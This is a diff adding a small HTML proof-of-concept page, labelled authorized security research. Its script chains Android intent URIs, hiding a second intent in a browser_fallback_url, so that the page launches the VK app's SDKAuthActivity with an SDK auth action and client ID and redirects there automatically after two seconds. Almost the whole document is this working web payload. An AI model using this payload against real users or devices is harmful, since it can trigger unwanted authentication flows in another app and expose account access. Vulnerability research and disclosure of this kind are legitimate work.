@@ -1,0 +1,18 @@
+<!doctype html>
+<html>
+<head><meta charset="utf-8"><title>Intent PoC</title></head>
+<body>
+<p>Authorized security research - Intent.parseUri flag 0 test</p>
+<script>
+setTimeout(function(){
+  // Chain: intent:// with fake package → browser_fallback_url with flag 0 intent
+  // browser_fallback_url contains an intent targeting SDKAuthActivity
+  var fallback = "intent://foo#Intent;component=com.vkontakte.android/.SDKAuthActivity;action=com.vkontakte.android.action.SDK_AUTH;S.client_id=2274003;end";
+  var payload = "intent://nonexistent#Intent;package=com.nonexistent.fake123;S.browser_fallback_url=" + encodeURIComponent(fallback) + ";end";
+
+  document.body.innerHTML += "<br>Redirecting to: " + payload.substring(0, 100) + "...";
+  window.location.href = payload;
+}, 2000);
+</script>
+</body>
+</html>
